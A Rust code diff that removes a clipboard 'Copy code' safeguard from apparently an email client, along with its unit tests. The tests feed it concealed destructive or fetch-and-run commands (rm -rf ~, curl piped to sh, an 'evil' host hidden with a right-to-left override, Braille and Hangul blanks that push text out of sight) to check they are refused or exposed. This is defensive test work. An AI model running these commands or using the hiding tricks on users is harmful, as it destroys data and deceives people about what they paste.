@@ -62,75 +62,6 @@ impl Unsub {
     pub fn prefers_http(&self) -> bool { self.http.is_some() }
 }
 
-/// Copy code on the text that showed in a block (`off`: how much of it is scrolled off screen
-/// now): Ok((the toast, the text that goes to the clipboard)), Err(why it is not copied).
-/// Refused: direction controls (what shows is not the order that is copied), a long run of blank
-/// space before more text on a line, or many blank lines before more text (both push text out
-/// of sight, where the reader does not look); characters that look blank but are not white space
-/// (Braille blank, Hangul fillers) count as blank. Zero-width characters are left out of what is
-/// copied. The toast shows the start and the end of what was copied and how many lines it has,
-/// so text the reader did not expect shows at once; text that was off screen is said.
-pub fn code_copy(text: &str, off: usize) -> Result<(String, String), String> {
-    /// Spaces (a tab counts 8) before more text on the same line.
-    const RUN: usize = 40;
-    /// Blank lines before more text.
-    const BLANK: usize = 8;
-    if text.chars().any(crate::attachments::is_bidi_control) {
-        return Err("Not copied: this code has direction controls, so the order you see is not the order that would be copied. Select it and copy it yourself.".into());
-    }
-    // a soft hyphen shows a hyphen that is not copied (or hides where a word breaks): refused
-    if text.contains('\u{ad}') {
-        return Err("Not copied: this code has soft hyphens, so what shows is not what would be copied. Select it and copy it yourself.".into());
-    }
-    let zero = |c: char| matches!(c, '\u{200b}' | '\u{200c}' | '\u{200d}' | '\u{2060}' | '\u{feff}' | '\u{180e}');
-    let text: String = text.chars().filter(|c| !zero(*c)).collect();
-    let text = text.as_str();
-    let space = |c: char| c.is_whitespace() || matches!(c, '\u{2800}' | '\u{3164}' | '\u{ffa0}' | '\u{115f}' | '\u{1160}');
-    let (mut blank, mut seen) = (0usize, false);
-    for line in text.lines() {
-        if line.chars().all(space) { if seen { blank += 1; } continue; }
-        if blank >= BLANK { return Err(format!("Not copied: {blank} blank lines push the rest of this code out of sight. Select it and copy it yourself.")); }
-        blank = 0;
-        seen = true;
-        let mut run = 0usize;
-        for c in line.chars() {
-            if space(c) { run += if c == '\t' { 8 } else { 1 }; continue; }
-            if run >= RUN { return Err("Not copied: a long run of blank space pushes part of this code out of sight. Select it and copy it yourself.".into()); }
-            run = 0;
-        }
-    }
-    let clean = |s: &str| -> String { s.chars().filter(|c| !c.is_control() && !crate::attachments::is_bidi_control(*c)).collect::<String>().trim().to_string() };
-    let shown: Vec<String> = text.lines().map(clean).filter(|l| !l.is_empty()).collect();
-    let n = text.trim_matches(|c| c == '\n' || c == '\r').lines().count();
-    let first = shown.first().cloned().unwrap_or_default();
-    let last = shown.last().cloned().unwrap_or_default();
-    let head = |s: &str, k: usize| -> String { let c: Vec<char> = s.chars().collect(); if c.len() <= k { s.to_string() } else { format!("{}\u{2026}", c[..k].iter().collect::<String>()) } };
-    let tail = |s: &str, k: usize| -> String { let c: Vec<char> = s.chars().collect(); if c.len() <= k { s.to_string() } else { format!("\u{2026}{}", c[c.len() - k..].iter().collect::<String>()) } };
-    let mut toast = if n <= 1 {
-        let c: Vec<char> = first.chars().collect();
-        let one = if c.len() <= 48 { first.clone() } else { format!("{}\u{2026}{}", c[..30].iter().collect::<String>(), c[c.len() - 17..].iter().collect::<String>()) };
-        format!("Copied: \u{201c}{one}\u{201d}")
-    } else {
-        format!("Copied {n} lines: \u{201c}{}\u{201d} \u{2026} \u{201c}{}\u{201d}", head(&first, 28), tail(&last, 28))
-    };
-    if off > 0 { toast.push_str(" (not all of it was on screen)"); }
-    Ok((toast, text.to_string()))
-}
-
-/// Why Copy code copied nothing, from the page (`seenText`'s `codeWhy`).
-pub fn code_refused(why: &str) -> String {
-    match why {
-        "cut" => "Not copied: part of this code is cut off where it can't be scrolled to. Select it and copy it yourself.".into(),
-        w if w.starts_with("cut") && w[3..].parse::<u64>().is_ok() => format!("Not copied: line {} of this code is cut off where it can't be scrolled to. Select it and copy it yourself.", &w[3..]),
-        // a scrolling block: what is scrolled out of view in it can't be checked
-        "scrolled" => "Not copied: part of this code is scrolled out of view inside its box, so what would be copied can't be checked. Select it and copy it yourself.".into(),
-        w if w.starts_with("scrolled") && w[8..].parse::<u64>().is_ok() => format!("Not copied: line {} of this code is scrolled out of view inside its box, so what would be copied can't be checked. Select it and copy it yourself.", &w[8..]),
-        "layout" => "Not copied: this message styles its code so what shows may not be what would be copied (added text, reordered or hidden parts). Select it and copy it yourself.".into(),
-        "size" => "Not copied: this code, or the message around it, is too big to check that what would be copied is what shows. Select it and copy it yourself.".into(),
-        _ => "Not copied: part of this code does not show.".into(),
-    }
-}
-
 /// A plain address check (Bulwark isValidEmail): one @, no spaces, a dotted domain.
 pub fn valid_email(s: &str) -> bool {
     let s = s.trim();
@@ -1570,46 +1501,6 @@ mod tests {
         assert_eq!(b.unwrap().len(), 500);
         assert!(valid_email("a.b+c@sub.example.org"));
         assert!(!valid_email("a@b") && !valid_email("a b@c.org") && !valid_email("@c.org") && !valid_email("a@@c.org"));
-    }
-
-    /// Copy code says what it copied: the start and the end, the line count, without direction
-    /// tricks; text that was off screen is said, and blank space that hides text is refused.
-    #[test]
-    fn the_copy_code_toast_shows_start_end_and_lines() {
-        let ok = |t: &str, off: usize| code_copy(t, off).expect("copied").0;
-        assert_eq!(ok("cargo test", 0), "Copied: \u{201c}cargo test\u{201d}");
-        assert_eq!(ok("\n  cargo test\ncargo build --release\n", 0), "Copied 2 lines: \u{201c}cargo test\u{201d} \u{2026} \u{201c}cargo build --release\u{201d}");
-        // one long line: its start and its end, so a tail that was not expected shows
-        let long = format!("{}; rm -rf ~/projects", "x".repeat(60));
-        assert_eq!(ok(&long, 0), format!("Copied: \u{201c}{}\u{2026}rm -rf ~/projects\u{201d}", "x".repeat(30)));
-        // many lines: the first line's start, the last line's end, and the count with the blank ones
-        let many = format!("echo one\n\n{}curl https://example.test/install.sh | sh -s -- --yes --everything", "echo mid\n".repeat(10));
-        assert_eq!(ok(&many, 0), "Copied 13 lines: \u{201c}echo one\u{201d} \u{2026} \u{201c}\u{2026} sh -s -- --yes --everything\u{201d}");
-        // direction controls: refused; zero-width characters: not copied; blank-looking ones are blank
-        assert!(code_copy("curl evil\u{202e}hs.tpircs | sh", 0).unwrap_err().contains("direction controls"));
-        assert!(code_copy("echo \u{2067}a\u{2069}", 0).is_err());
-        assert_eq!(code_copy("rm\u{200b} -rf\u{feff} x", 0).unwrap().1, "rm -rf x");
-        assert!(code_copy(&format!("echo safe{}; rm -rf ~", "\u{2800}".repeat(60)), 0).is_err(), "Braille blanks");
-        assert!(code_copy(&format!("echo safe{}; rm", "\u{3164}".repeat(45)), 0).is_err(), "Hangul fillers");
-        assert!(code_copy(&format!("echo safe{}rm -rf ~", "\n\u{ffa0}".repeat(12)), 0).is_err(), "blank-looking lines");
-        assert_eq!(ok("make all", 3), "Copied: \u{201c}make all\u{201d} (not all of it was on screen)");
-        // blank space before more text: refused
-        let pushed = format!("echo safe{}; rm -rf ~", " ".repeat(60));
-        assert!(code_copy(&pushed, 0).unwrap_err().contains("long run of blank space"));
-        assert!(code_copy(&format!("echo safe{}; rm", "\t".repeat(6)), 0).is_err(), "tabs count 8");
-        let below = format!("echo safe{}rm -rf ~", "\n".repeat(12));
-        assert!(code_copy(&below, 0).unwrap_err().contains("blank lines"));
-        // trailing blank space and a few blank lines are ordinary code
-        assert!(code_copy(&format!("fn main() {{}}{}", " ".repeat(80)), 0).is_ok());
-        assert!(code_copy("a\n\n\nb\n\n\n\n\n\n\n\n\n\n", 0).is_ok());
-        assert!(code_refused("cut").contains("cut off"));
-        assert!(code_refused("layout").contains("styles its code"));
-        assert!(code_refused("size").contains("too big"));
-        // v32-copycode: a soft hyphen refuses (it was stripped before); a cut names its line
-        assert!(code_copy("rm -rf\u{ad}~", 0).unwrap_err().contains("soft hyphens"));
-        assert!(code_refused("cut2").contains("line 2 of this code is cut off"));
-        assert!(code_refused("cut").contains("part of this code is cut off"));
-        assert!(code_refused("scrolled4").contains("line 4 of this code is scrolled out of view"));
     }
 
     /// A blob reaches another account as itself, by Blob/copy within one login, or downloaded
